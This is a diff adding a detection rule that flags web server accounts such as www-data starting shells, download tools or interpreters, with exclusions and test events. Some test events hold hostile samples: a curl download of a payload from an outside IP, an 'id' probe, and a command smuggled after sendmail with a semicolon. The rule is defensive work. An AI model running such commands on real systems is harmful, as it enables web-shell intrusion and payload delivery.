@@ -1,0 +1,41 @@
+title: Web server account started a shell
+id: openlog.sensor-web-account-shell
+status: stable
+description: >-
+  The account of a web server started a shell, a download tool or an interpreter without anybody being logged in. It is the first trace of a web shell or
+  of a hole in a website that runs commands. What cron, a service or a container starts as this account, the mail function of PHP and the workers of
+  Laravel are left out.
+level: critical
+tags: [attack.persistence, attack.execution, attack.t1505.003, attack.t1059.004]
+logsource: {product: linux, category: process_creation}
+detection:
+  account: {User: [www-data, apache, nginx, httpd, lighttpd, caddy, wwwrun]}
+  tool:
+    - {Tool: [shell, download]}
+    - {Image|re: '/(python|perl|ruby|lua|node|nodejs|tclsh)[0-9.]*$'}
+  # cron and su have a login; a person who works as this account does too.
+  person: {LogonUser|re: '.'}
+  started:
+    ParentImage|re: '/(systemd|init|cron|crond|busybox|su|sudo|runuser|setpriv|gosu|su-exec|supervisord|containerd-shim[a-z0-9-]*|runc|crun|conmon|tini|dumb-init|docker-init|catatonit)$'
+  mail: {CommandLine|re: '^(/\S*/)?(ba|da)?sh -c (-- )?/usr/(s?bin|lib)/sendmail( [\w@.=+-]+)*\s*$'}
+  worker: {ParentImage|re: '/php[0-9.]*$', CommandLine|re: '\bartisan\b'}
+  condition: account and tool and not person and not started and not mail and not worker
+falsepositives:
+  - A website that runs programs itself, for example to make thumbnails or PDF files. Accept it with a pattern for this rule and program.
+openlog:
+  finding: 'Web server account {User} started {Image}'
+  item: '{User}: {Image} from {ParentImage}'
+  remediation: >-
+    Look at the process chain and at the requests of that minute. If the website does not do this itself, take it offline and look for files that were
+    written to its directories lately.
+  tests:
+    - {expect: match, event: {Image: /usr/bin/dash, ParentImage: /usr/sbin/php-fpm8.2, User: www-data, Tool: shell, CommandLine: 'sh -c id'}}
+    - {expect: match, event: {Image: /usr/bin/curl, ParentImage: /usr/bin/dash, User: www-data, Tool: download, CommandLine: 'curl -o /tmp/x http://203.0.113.9/x'}}
+    - {expect: match, event: {Image: /usr/bin/python3.12, ParentImage: /usr/sbin/apache2, User: www-data, Tool: interpreter, CommandLine: 'python3 -c x'}}
+    - {expect: match, event: {Image: /usr/bin/dash, ParentImage: /usr/sbin/php-fpm8.2, User: www-data, Tool: shell, CommandLine: 'sh -c /usr/sbin/sendmail -t; id'}}
+    - {expect: clean, event: {Image: /usr/bin/dash, ParentImage: /usr/sbin/php-fpm8.2, User: www-data, Tool: shell, CommandLine: 'sh -c /usr/sbin/sendmail -t -i '}}
+    - {expect: clean, event: {Image: /usr/bin/dash, ParentImage: /usr/sbin/cron, User: www-data, Tool: shell, CommandLine: '/bin/sh -c php /var/www/app/cron.php'}}
+    - {expect: clean, event: {Image: /usr/bin/bash, ParentImage: /usr/bin/sudo, User: www-data, LogonUser: alice, Tool: shell, CommandLine: bash}}
+    - {expect: clean, event: {Image: /usr/bin/dash, ParentImage: /usr/bin/php8.3, User: www-data, Tool: shell, CommandLine: "sh -c exec '/usr/bin/php8.3' 'artisan' 'queue:work'"}}
+    - {expect: clean, event: {Image: /usr/bin/php-cgi8.2, ParentImage: /usr/sbin/apache2, User: www-data, Tool: interpreter, CommandLine: php-cgi}}
+    - {expect: clean, event: {Image: /usr/bin/dash, ParentImage: /usr/bin/make, User: alice, Tool: shell, CommandLine: 'sh -c true'}}
